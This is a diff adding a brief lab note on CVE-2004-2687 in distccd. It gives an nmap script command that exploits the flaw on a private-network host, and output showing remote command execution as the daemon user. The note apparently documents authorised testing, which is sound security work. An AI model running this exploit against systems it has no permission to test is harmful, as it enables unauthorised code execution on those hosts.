@@ -1,0 +1,20 @@
+# distccd CVE-2004-2687
+
+Command:
+```bash
+sudo nmap -p 3632 --script distcc-cve2004-2687 192.168.100.227
+```
+Output excerpt:
+```
+PORT     STATE SERVICE
+3632/tcp open  distccd
+| distcc-cve2004-2687:
+|   VULNERABLE:
+|   distcc Daemon Command Execution
+|     State: VULNERABLE (Exploitable)
+|     IDs:  CVE:CVE-2004-2687
+|     Risk factor: High
+|     Extra information:
+|       uid=1(daemon) gid=1(daemon) groups=1(daemon)
+```
+```
